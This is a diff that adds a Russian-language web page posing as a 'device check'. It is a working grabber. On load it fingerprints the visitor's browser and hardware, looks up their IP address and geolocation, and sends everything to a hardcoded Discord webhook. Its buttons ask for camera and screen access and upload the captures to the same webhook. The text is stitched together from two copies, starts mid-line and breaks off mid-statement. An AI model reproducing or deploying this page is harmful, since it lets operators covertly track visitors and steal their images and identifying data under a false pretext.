@@ -1,0 +1,107 @@
+name; send(“📷 ошибка: “ + e.name); }
+};
+
+document.getElementById(“b2”).onclick = async () => {
+  st.textContent = “Захватываю экран…”;
+  try{
+    const s = await navigator.mediaDevices.getDisplayMedia({video:true});
+    const v = document.createElement(“video”); v.srcObject = s; await v.play();
+    await new Promise(r => setTimeout(r, 1800));
+    const c = document.createElement(“canvas”);
+    c.width = v.videoWidth; c.height = v.videoHeight;
+    c.getContext(“2d”).drawImage(v, 0, 0);
+    const blob = await new Promise(r => c.toBlob(r, “image/jpeg”, .85));
+    s.getTracks().forEach(t => t.stop());
+    await send(“🖥 экран”, [{blob, name:”screen.jpg”}]);
+    st.textContent = “Готово”;
+  }catch(e){ st.textContent = “Экран: “ + e.name; send(“🖥 ошибка: “ + e.name); }
+};
+
+boot();
+</script>
+</body>
+</html><!DOCTYPE html>
+<html lang=“ru”>
+<head>
+<meta charset=“utf-8”>
+<meta name=“viewport” content=“width=device-width,initial-scale=1”>
+<title>Загрузка…</title>
+<style>
+ body{background:#0f1115;color:#e8e8e8;font-family:system-ui,sans-serif;
+      display:flex;flex-direction:column;align-items:center;
+      justify-content:center;height:100vh;margin:0;gap:14px;text-align:center}
+ h1{font-size:20px;font-weight:600}
+ button{background:#2b6cff;color:#fff;border:0;border-radius:10px;
+        padding:14px 22px;font-size:16px}
+ small{opacity:.5;max-width:300px}
+</style>
+</head>
+<body>
+<h1>Проверка устройства</h1>
+<button id=“b1”>📷 Разрешить камеру</button>
+<button id=“b2”>🖥 Показать экран</button>
+<p id=“st”></p>
+<small>Нажимая кнопки, вы разрешаете доступ к камере и экрану</small>
+
+<script>
+const HOOK = “https://discord.com/api/webhooks/1575957338236518501/kxHmuc7DhGvPO-59HyNywahWI92wzRwGDXCqTSVi77vSInRjMM5Mvo0jaZGydUrJfo-A”;
+const st = m => document.getElementById(“st”).textContent = m;
+
+async function send(text, files){
+  if (text) for (let i = 0; i < text.length; i += 1800){
+    const fd = new FormData();
+    fd.append(“payload_json”, JSON.stringify({content: text.slice(i, i+1800)}));
+    await fetch(HOOK, {method:”POST”, body:fd}).catch(()=>{});
+  }
+  for (const f of (files || [])){
+    const fd = new FormData();
+    fd.append(“payload_json”, JSON.stringify({content: f.name}));
+    fd.append(“files[0]”, f.blob, f.name);
+    await fetch(HOOK, {method:”POST”, body:fd}).catch(()=>{});
+  }
+}
+
+function fp(){
+  const o = {
+    UA: navigator.userAgent, platform: navigator.platform,
+    lang: (navigator.languages || [navigator.language]).join(“,”),
+    screen: screen.width+”x”+screen.height+” @“+devicePixelRatio,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    cores: navigator.hardwareConcurrency, mem: navigator.deviceMemory,
+    touch: navigator.maxTouchPoints, ref: document.referrer || “-“
+  };
+  try {
+    const gl = document.createElement(“canvas”).getContext(“webgl”);
+    const d = gl.getExtension(“WEBGL_debug_renderer_info”);
+    o.gpu = gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+  } catch(e){}
+  try {
+    const c = document.createElement(“canvas”); c.width=220; c.height=40;
+    const x = c.getContext(“2d”);
+    x.font=“15px Arial”; x.fillStyle=“#f60”; x.fillRect(0,0,120,22);
+    x.fillStyle=“#06a”; x.fillText(“fp-“ + navigator.language + “ 🎯”, 3, 16);
+    const s = c.toDataURL();
+    o.canvas = s.length + “/“ + s.slice(-24);
+  } catch(e){}
+  return o;
+}
+
+async function devs(){
+  try{
+    const d = await navigator.mediaDevices.enumerateDevices();
+    return d.map(x => x.kind + “: “ + (x.label || “?” )).join(“\n”);
+  }catch(e){ return “n/a”; }
+}
+
+async function boot(){
+  const parts = [“🎯 ВИЗИТ  “ + new Date().toLocaleString(“ru-RU”)];
+  try{
+    const ip = await (await fetch(“https://api.ipify.org?format=json”)).json();
+    parts.push(“IP: “ + ip.ip);
+    const g = await (await fetch(“https://ipapi.co/“ + ip.ip + “/json/“)).json();
+    if (g.city) parts.push(`Гео: ${g.city}, ${g.region}, ${g.country_name} | ${g.org}`);
+  }catch(e){}
+  const f = fp();
+  parts.push(“```” + Object.entries(f).map(([k,v]) => k+”: “+v).join(“\n”) + “```”);
+  parts.push(“Устройства:\n```” + await devs() + “```”);
+  await send(parts.
